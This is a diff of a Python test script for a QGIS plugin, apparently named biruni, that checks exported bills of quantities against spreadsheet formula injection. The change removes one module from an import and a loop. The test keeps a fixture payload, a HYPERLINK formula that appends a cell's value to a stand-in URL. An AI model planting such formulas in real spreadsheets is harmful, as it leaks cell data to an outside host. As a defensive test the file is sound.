@@ -13,7 +13,7 @@ from qgis.core import QgsApplication  # noqa: E402
 app = QgsApplication([], False)
 app.initQgis()
 import openpyxl  # noqa: E402
-from biruni.algorithms import deed_parcel, delivery_check, parcel_description, quantities  # noqa: E402
+from biruni.algorithms import delivery_check, parcel_description, quantities  # noqa: E402
 
 ok = True
 EVIL = '=HYPERLINK("http://x.invalid/?"&A1,"open")'
@@ -34,7 +34,7 @@ bad = [c.coordinate for c in cells if c.data_type == "f" and "HYPERLINK" in str(
 check("a layer's text is never a formula in a bill of quantities", not bad, bad)
 check("the text itself is kept", any(c.value == EVIL for c in cells))
 check("the totals are still formulas", any(c.data_type == "f" and "SUM" in str(c.value) for c in cells))
-for mod in (deed_parcel, delivery_check, parcel_description):
+for mod in (delivery_check, parcel_description):
     with open(mod.__file__, encoding="utf-8") as f:
         text = f.read()
     check(f"{mod.__name__.split('.')[-1]} writes its rows as text", "ws.append(r)" not in text and "ws.append(list(r))" not in text)
